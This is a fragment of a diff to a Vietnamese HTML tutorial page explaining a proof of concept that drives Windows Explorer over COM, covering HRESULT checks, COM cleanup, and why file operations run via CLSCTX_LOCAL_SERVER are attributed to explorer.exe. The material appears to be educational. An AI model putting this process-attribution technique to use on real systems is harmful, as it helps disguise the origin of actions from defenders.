+              <p class="tl">In ra: "[3. Get .Document] IShellFolderViewDual3 (Dispatch)"</p>
+              <p class="tl">Giúp xác nhận: đúng interface đã được lấy ở mỗi bước.</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-info">
+          <div class="callout-icon">📌</div>
+          <div class="callout-content">
+            <strong class="callout-title">Pattern HRESULT — Kiểm tra lỗi COM</strong>
+            <p>Mỗi bước COM đều kiểm tra <code>SUCCEEDED(hr)</code> trước khi tiếp tục. <span class="term" data-definition="HRESULT là kiểu trả về chuẩn của COM — một số nguyên 32-bit cho biết thành công hay thất bại. S_OK (0) = thành công. Giá trị âm = lỗi. SUCCEEDED(hr) kiểm tra bit cao nhất: 0 = OK, 1 = lỗi.">HRESULT</span> là mã lỗi COM — nếu bất kỳ bước nào thất bại (ví dụ: không có cửa sổ Explorer nào mở), toàn bộ chuỗi dừng lại. POC cũng gọi <code>VariantClear()</code> và <code>Release()</code> để giải phóng tài nguyên COM khi xong — COM yêu cầu dọn dẹp thủ công.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 6: Why RPC matters -->
       <section class="screen animate-in">
         <h2 class="screen-heading">Tại sao file operation được "gán" cho Explorer?</h2>
         <p>Điểm mấu chốt: <code>CLSID_ShellWindows</code> được tạo với flag <code>CLSCTX_LOCAL_SERVER</code>. Nghĩa là đối tượng COM chạy trong <strong>process khác</strong> — cụ thể là explorer.exe.</p>
